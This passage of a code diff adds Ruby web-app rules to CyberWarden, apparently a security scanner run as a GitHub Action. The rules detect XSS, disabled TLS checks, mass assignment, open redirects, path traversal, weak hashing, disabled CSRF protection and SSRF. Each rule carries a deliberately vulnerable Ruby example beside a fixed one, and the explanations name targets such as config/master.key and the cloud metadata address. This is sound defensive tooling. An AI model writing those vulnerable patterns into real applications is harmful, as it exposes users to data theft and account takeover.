+        "html_safe and raw switch off Rails' automatic escaping. If the text includes anything a visitor typed, they can add <script> tags that run in other people's browsers (XSS).",
+        "Let Rails escape it, or use sanitize() / content_tag with the user text as content",
+        '"<b>#{comment}</b>".html_safe',
+        "content_tag(:b, comment)"
+      );
+    }
+  }
+);
+var tlsRule3 = rubyRule(
+  {
+    id: "webapp-rb-tls-off",
+    name: "Ruby: HTTPS certificate checks switched off",
+    description: "Finds OpenSSL::SSL::VERIFY_NONE and ssl_verify / verify_ssl options set to false.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\bssl\s*(?::|=>)\s*\{[^}\n]*\bverify\s*(?::|=>)\s*false\b|\bVERIFY_NONE\b|\b(?:ssl_verify(?:_peer|_mode|_host)?|verify_ssl|ssl_verifypeer|ssl_verifyhost)\b\s*(?::|=>|=)\s*(?:false|0)\b/g)) {
+      add2(
+        out,
+        "webapp-rb-tls-off",
+        "high",
+        file2,
+        match.index ?? 0,
+        "HTTPS certificate checking is switched off",
+        "Without the certificate check your app will talk to anyone pretending to be the real server, so someone on the network can read passwords and keys and change the replies.",
+        "Remove the setting; for a private certificate, add it with ca_file instead",
+        "http.verify_mode = OpenSSL::SSL::VERIFY_NONE",
+        "http.verify_mode = OpenSSL::SSL::VERIFY_PEER"
+      );
+    }
+  }
+);
+var massAssignRule = rubyRule(
+  {
+    id: "webapp-rb-mass-assignment",
+    name: "Ruby: every request field accepted (mass assignment)",
+    description: "Finds params.permit! and to_unsafe_h, which let a visitor set any field such as admin or role.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\.\s*permit!|\.\s*to_unsafe_h(?:ash)?\b/g)) {
+      add2(
+        out,
+        "webapp-rb-mass-assignment",
+        match[0].includes("permit") ? "high" : "medium",
+        file2,
+        match.index ?? 0,
+        "Every field from the request is accepted",
+        "permit! lets a visitor set any column, for example adding admin=true or changing someone else's user_id when they update their profile.",
+        "List the allowed fields with permit(:name, :email)",
+        "User.update(params.require(:user).permit!)",
+        "User.update(params.require(:user).permit(:name, :email))"
+      );
+    }
+  }
+);
+var redirectRule = rubyRule(
+  {
+    id: "webapp-rb-open-redirect",
+    name: "Ruby: redirect to an address from the request",
+    description: "Finds redirect_to given params, cookies or the referer.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\bredirect_to\s*\(?\s*(?:params|cookies\s*\[|request\.(?:referr?er|params|query_parameters)|"[^"\n]*#\{[^}]*(?:params|request|cookies))|\bredirect_back\b[^\n]*\bfallback_location\s*:\s*(?:params|request\.)/g)) {
+      add2(
+        out,
+        "webapp-rb-open-redirect",
+        "high",
+        file2,
+        match.index ?? 0,
+        "Visitors are sent to an address from the request",
+        "Anyone can make a link to your site that bounces visitors to a fake login page. It looks trustworthy because it starts with your address (open redirect, used in phishing).",
+        "Only redirect to paths in your app, or to a fixed list of hosts",
+        "redirect_to params[:return_to]",
+        "redirect_to safe_return_path(params[:return_to]) || root_path"
+      );
+    }
+  }
+);
+var pathRule3 = rubyRule(
+  {
+    id: "webapp-rb-path-traversal",
+    name: "Ruby: file paths from the request",
+    description: "Finds File/IO read, open, write and delete, send_file, File.join and FileUtils given request values.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\brender\s*\(?\s*(?:file|template)\s*:|\b(?:File|IO)\s*\.\s*(?:read|open|write|binread|binwrite|readlines|foreach|delete|unlink|join|expand_path)\b|(?<![\w.])send_file\b|\bFileUtils\s*\.\s*(?:rm|rm_r|rm_rf|rm_f|cp|cp_r|mv|remove_file)\b|\bRails\s*\.\s*root\s*\.\s*join\b/g)) {
+      const args = rubyArgs(code, (match.index ?? 0) + match[0].length);
+      if (!UNTRUSTED2.test(args)) continue;
+      add2(
+        out,
+        "webapp-rb-path-traversal",
+        "high",
+        file2,
+        match.index ?? 0,
+        "A file path comes from the request",
+        "A visitor can send ../../ in a name to reach files outside the folder you meant, and read secrets like config/master.key or delete files.",
+        "Use File.basename on the name, then check the full path still starts with your folder",
+        'send_file Rails.root.join("uploads", params[:name])',
+        'send_file Rails.root.join("uploads", File.basename(params[:name]))'
+      );
+    }
+  }
+);
+var weakCryptoRule3 = rubyRule(
+  {
+    id: "webapp-rb-weak-crypto",
+    name: "Ruby: weak hashing or guessable random numbers for secrets",
+    description: "Finds Digest::MD5/SHA1 on passwords or tokens, and rand/Random/sample/shuffle used to make secrets.",
+    severity: "medium"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\bDigest\s*::\s*(?:MD5|SHA1)\b/g)) {
+      const line = lineTextAt(code, match.index ?? 0);
+      if (!SECRET_WORD2.test(line)) continue;
+      add2(
+        out,
+        "webapp-rb-weak-crypto",
+        /pass|pwd/i.test(line) ? "high" : "medium",
+        file2,
+        match.index ?? 0,
+        "MD5/SHA1 is used for a password or secret",
+        "MD5 and SHA1 are fast and broken, so stolen hashes can be cracked quickly.",
+        "Use has_secure_password (bcrypt) for passwords and OpenSSL::HMAC with SHA256 for signatures",
+        "Digest::MD5.hexdigest(password)",
+        "BCrypt::Password.create(password)"
+      );
+    }
+    for (const match of findAll(code, /(?<![\w.])rand\s*\(|\bRandom\s*\.\s*(?:rand|new)\b|\.\s*(?:sample|shuffle)\b/g)) {
+      const line = lineTextAt(code, match.index ?? 0);
+      if (!SECRET_WORD2.test(line)) continue;
+      add2(
+        out,
+        "webapp-rb-weak-crypto",
+        "medium",
+        file2,
+        match.index ?? 0,
+        "Secret values are made with guessable random numbers",
+        "rand and Random are not secret: after seeing some values an attacker can predict the rest, including reset tokens and codes.",
+        "Use SecureRandom for anything secret",
+        "token = rand(36**20).to_s(36)",
+        "token = SecureRandom.urlsafe_base64(24)"
+      );
+    }
+  }
+);
+var csrfRule = rubyRule(
+  {
+    id: "webapp-rb-csrf-off",
+    name: "Ruby: CSRF protection switched off",
+    description: "Finds skip_before_action :verify_authenticity_token, skip_forgery_protection and allow_forgery_protection = false.",
+    severity: "medium"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\bskip_(?:before_action|before_filter)\s+:verify_authenticity_token\b|\bskip_forgery_protection\b|\ballow_forgery_protection\s*=\s*false\b/g)) {
+      add2(
+        out,
+        "webapp-rb-csrf-off",
+        "medium",
+        file2,
+        match.index ?? 0,
+        "Protection against forged form posts is switched off",
+        "Without CSRF protection, another website can make a logged-in visitor's browser submit forms to your app, for example changing their email or sending money. API-only controllers that use tokens instead of cookies are the exception.",
+        "Keep protect_from_forgery on; for token-based APIs, inherit from ActionController::API instead",
+        "skip_before_action :verify_authenticity_token",
+        "class Api::BaseController < ActionController::API  # no cookie sessions, so no CSRF risk"
+      );
+    }
+  }
+);
+var ssrfRule2 = rubyRule(
+  {
+    id: "webapp-rb-ssrf",
+    name: "Ruby: server fetches a web address the visitor chose",
+    description: "Finds URI.open, Net::HTTP, HTTParty, Faraday, RestClient and Excon calls whose address comes from the request.",
+    severity: "high"
+  },
+  (file2, code, out) => {
+    for (const match of findAll(code, /\bURI\s*\.\s*open\b|\bNet::HTTP\s*\.\s*(?:get|get_response|post_form|start)\b|\bHTTParty\s*\.\s*(?:get|post|put|patch|delete|head)\b|\bFaraday\s*\.\s*(?:get|post|new)\b|\bRestClient\s*\.\s*(?:get|post|put|delete)\b|\bExcon\s*\.\s*(?:get|post|new)\b/g)) {
+      const args = rubyArgs(code, (match.index ?? 0) + match[0].length);
+      const address = splitArgs2(args)[0] ?? "";
+      if (!UNTRUSTED2.test(address)) continue;
+      add2(
+        out,
+        "webapp-rb-ssrf",
+        "high",
+        file2,
+        match.index ?? 0,
+        "The server fetches an address the visitor chose",
+        "A visitor can make your server call internal addresses, like the cloud metadata service at 169.254.169.254 or an admin page, and see the reply (server-side request forgery).",
+        "Only allow addresses on a fixed list of hosts, and block private and local IP ranges",
+        "URI.open(params[:url])",
+        "url = allowed_url!(params[:url]); Net::HTTP.get(URI(url))"
+      );
+    }
+  }
+);
+var rubyRules = [
+  codeExecRule2,
+  shellRule2,
+  sqlRule3,
+  deserializeRule2,
+  xssRule,
+  tlsRule3,
+  massAssignRule,
+  redirectRule,
+  pathRule3,
+  weakCryptoRule3,
+  csrfRule,
+  ssrfRule2
 ];
 
 // src/rules/purple-team.ts
@@ -46968,13 +49060,18 @@ function getBuiltinRules() {
     ...defenseInDepthRules,
     // Web-app rules.
     ...webAppRules,
+    // Python, Rust and package-list rules.
+    ...pythonRules,
+    ...rustRules,
+    ...rubyRules,
+    ...dependencyRules,
     // Purple-Team hardened rules.
     ...purpleTeamRules
   ];
 }
 
 // src/harness-adapters/index.ts
-import { existsSync as existsSync2, statSync as statSync4 } from "fs";
+import { existsSync as existsSync3, statSync as statSync4 } from "fs";
 import { join as join4 } from "path";
 var ADAPTERS = [
   {
@@ -47239,7 +49336,7 @@ function detectAdapter(rootPath, adapter) {
 function markerExists(rootPath, marker) {
   try {
     const fullPath = join4(rootPath, marker.path);
-    if (!existsSync2(fullPath)) return false;
+    if (!existsSync3(fullPath)) return false;
     const stats = statSync4(fullPath);
     switch (marker.kind) {
       case "file":
@@ -47255,11 +49352,25 @@ function markerExists(rootPath, marker) {
 }
 
 // src/scanner/index.ts
-var WEB_FILE_TYPES = /* @__PURE__ */ new Set(["web-code", "web-html", "web-env", "web-gitignore", "web-git-tracked"]);
+var WEB_FILE_TYPES = /* @__PURE__ */ new Set([
+  "web-code",
+  "web-html",
+  "web-env",
+  "web-gitignore",
+  "web-git-tracked",
+  // Python, Rust and package-list files (CyberWarden hardening, Dec 2026)
+  "web-python",
+  "web-rust",
+  "web-manifest",
+  // Ruby files (CyberWarden round 2, Dec 30)
+  "web-ruby"
+]);
+var NEWER_WEB_TYPES = /* @__PURE__ */ new Set(["web-python", "web-rust", "web-ruby", "web-manifest"]);
+var WEB_CODE_TYPES = /* @__PURE__ */ new Set(["web-code", "web-html", "web-python", "web-rust", "web-ruby"]);
 var WEB_SHARED_RULE_IDS = /* @__PURE__ */ new Set(["secrets-hardcoded"]);
 function scan(targetPath, options = {}) {
   const configTarget = discoverConfigFiles(targetPath);
-  const target = options.web ? withWebFiles(configTarget) : configTarget;
+  const target = options.web ? withWebFiles(configTarget, options.webLanguages ?? "all") : configTarget;
   const rules = [...getBuiltinRules(), ...options.extraRules ?? []];
   const findings = sortBySeverity([
     ...runRules(target.files, rules, target.path),
@@ -47269,9 +49380,9 @@ function scan(targetPath, options = {}) {
   const harnessAdapters = detectHarnessAdapters(targetPath);
   return { target, findings, skillHealth, harnessAdapters, ...options.web ? { webScan: true } : {} };
 }
-function withWebFiles(target) {
+function withWebFiles(target, languages) {
   const seen = new Set(target.files.map((file2) => file2.path));
-  const webFiles = discoverWebAppFiles(target.path).filter((file2) => !seen.has(file2.path));
+  const webFiles = discoverWebAppFiles(target.path).filter((file2) => !seen.has(file2.path) && (languages === "all" || !NEWER_WEB_TYPES.has(file2.type)));
   return { ...target, files: [...target.files, ...webFiles] };
 }
 function ruleAppliesToFile(rule, file2) {
@@ -47279,7 +49390,7 @@ function ruleAppliesToFile(rule, file2) {
   const isWebRule = rule.category === "webapp";
   if (isWebRule) return isWebFile;
   if (!isWebFile) return true;
-  return WEB_SHARED_RULE_IDS.has(rule.id) && (file2.type === "web-code" || file2.type === "web-html");
+  return WEB_SHARED_RULE_IDS.has(rule.id) && WEB_CODE_TYPES.has(file2.type);
 }
 function runRules(files, rules, scanRoot) {
   const findings = [];
@@ -48581,7 +50692,7 @@ function normalizeUri(uri) {
 
 // src/evidence-pack/index.ts
 import { createHash as createHash2 } from "crypto";
-import { existsSync as existsSync3, mkdirSync as mkdirSync2, readFileSync as readFileSync3, writeFileSync as writeFileSync2 } from "fs";
+import { existsSync as existsSync4, mkdirSync as mkdirSync2, readFileSync as readFileSync3, writeFileSync as writeFileSync2 } from "fs";
 import { basename as basename8, join as join5, resolve as resolve3 } from "path";
 import { homedir as homedir3 } from "os";
 
@@ -49775,7 +51886,7 @@ function verifyEvidencePack(outputDir) {
   const resolvedOutputDir = resolve3(outputDir);
   const manifestPath = resolve3(resolvedOutputDir, "manifest.json");
   const errors = [];
-  if (!existsSync3(manifestPath)) {
+  if (!existsSync4(manifestPath)) {
     return {
       ok: false,
       outputDir: resolvedOutputDir,
@@ -49811,7 +51922,7 @@ function verifyEvidencePack(outputDir) {
         actualBytes: null
       };
     }
-    if (!existsSync3(artifactPath)) {
+    if (!existsSync4(artifactPath)) {
       errors.push(`${artifact.file} is missing`);
       return {
         file: artifact.file,
@@ -49896,8 +52007,8 @@ function compact(value) {
   const entries = Object.entries(value).filter(([, entryValue]) => typeof entryValue === "string" && entryValue.length > 0);
   return Object.fromEntries(entries);
 }
-function writeText(outputDir, fileName, content) {
-  writeFileSync2(resolve3(outputDir, fileName), normalizeText(content));
+function writeText(outputDir, fileName2, content) {
+  writeFileSync2(resolve3(outputDir, fileName2), normalizeText(content));
 }
 function normalizeText(content) {
   return content.endsWith("\n") ? content : `${content}
@@ -50440,15 +52551,17 @@ async function run() {
   const evidencePackPath = getInput("evidence-pack", "");
   const verifyEvidencePackOutput = getInput("verify-evidence-pack", "true") === "true";
   const webScan = getInput("web", "false") === "true";
+  const webMoreLanguages = getInput("web-more-languages", "false") === "true";
   const workspace = process.env.GITHUB_WORKSPACE ?? process.cwd();
   const targetPath = resolve4(workspace, inputPath);
-  if (!existsSync7(targetPath)) {
+  if (!existsSync8(targetPath)) {
     console.log(`::error::CyberWarden: Path does not exist: ${targetPath}`);
     process.exitCode = 1;
     return;
   }
   console.log(`CyberWarden: Scanning ${targetPath}`);
   console.log(`  web: ${webScan}`);
+  console.log(`  web-more-languages: ${webMoreLanguages}`);
   console.log(`  min-severity: ${minSeverity}`);
   console.log(`  fail-on-findings: ${failOnFindings}`);
   console.log(`  format: ${format}`);
@@ -50457,7 +52570,7 @@ async function run() {
     console.log(`  fail-on-policy: ${failOnPolicy}`);
   }
   console.log("");
-  const result = scan(targetPath, { web: webScan });
+  const result = scan(targetPath, { web: webScan, webLanguages: webMoreLanguages ? "all" : "js" });
   const filteredResult = {
     ...result,
     findings: result.findings.filter((f) => isAtOrAboveSeverity(f, minSeverity))
